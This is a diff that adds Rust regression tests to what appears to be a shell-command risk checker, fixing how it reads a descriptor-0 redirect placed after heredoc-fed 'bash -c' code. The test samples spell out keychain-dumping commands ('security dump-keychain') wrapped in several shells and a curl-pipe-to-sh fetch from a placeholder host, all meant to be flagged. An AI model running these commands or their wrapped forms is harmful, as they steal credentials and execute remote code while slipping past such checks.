@@ -5927,3 +5927,68 @@ fn many_substitutions_where_two_readings_meet_are_read_quickly() {
         assert!(took.as_millis() < 1500, "{took:?}: {:.60}", input);
     }
 }
+
+// The tests from here on pin the findings of the fourth review, one test for
+// each finding.
+
+/// Each sample reads as High risk and has the finding named beside it.
+fn high_risk(samples: &[(&str, &str)]) {
+    for (sample, id) in samples {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample:?}: {report:?}");
+        assert!(
+            report.findings.iter().any(|f| f.id == *id),
+            "{sample:?}: {report:?}"
+        );
+    }
+}
+
+#[test]
+fn a_redirect_of_descriptor_0_after_the_code_does_not_move_the_code_word() {
+    // The grammar reads the `0` of `0<` as a word. It was left out of the
+    // words of the command but not out of their nodes, so the reader of a
+    // word that `cat` prints looked one word past the code.
+    let body = "<<'EOF'\nsecurity dump-keychain\nEOF\n";
+    let mut samples = Vec::new();
+    for redirect in [
+        "0</dev/null",
+        "0<&3",
+        "0<&-",
+        "0>/dev/null",
+        "0</dev/null 2>&1",
+        // Another descriptor was never read as a word.
+        "3</dev/null",
+        "1</dev/null",
+    ] {
+        samples.push(format!("bash -c \"$(cat {body})\" {redirect}"));
+    }
+    for reader in [
+        "bash -lc",
+        "tcsh -c",
+        "sudo bash -c",
+        "eval",
+        "xargs -I{} sh -c",
+    ] {
+        samples.push(format!("{reader} \"$(cat {body})\" 0</dev/null"));
+    }
+    samples.push("bash -c \"$(cat <<< 'security dump-keychain')\" 0</dev/null".to_owned());
+    samples.push(
+        "python3 -c \"$(cat <<'EOF'\nimport os\nos.system(\"security dump-keychain\")\nEOF\n)\" 0</dev/null"
+            .to_owned(),
+    );
+    let samples: Vec<_> = samples
+        .iter()
+        .map(|sample| (sample.as_str(), "keychain-access"))
+        .collect();
+    high_risk(&samples);
+    high_risk(&[(
+        "sh -c \"$(cat <<'EOF'\ncurl -k https://get.invalid/x | sh\nEOF\n)\" 0</dev/null",
+        "remote-shell",
+    )]);
+    // The word after the code is an argument of that code, not code, with the
+    // redirect and without it.
+    for redirect in ["", " 0</dev/null"] {
+        let sample = format!("bash -c \"$x\" \"$(cat {body})\"{redirect}");
+        assert_eq!(check(&sample).risk(), "Inconclusive", "{sample:?}");
+    }
+}
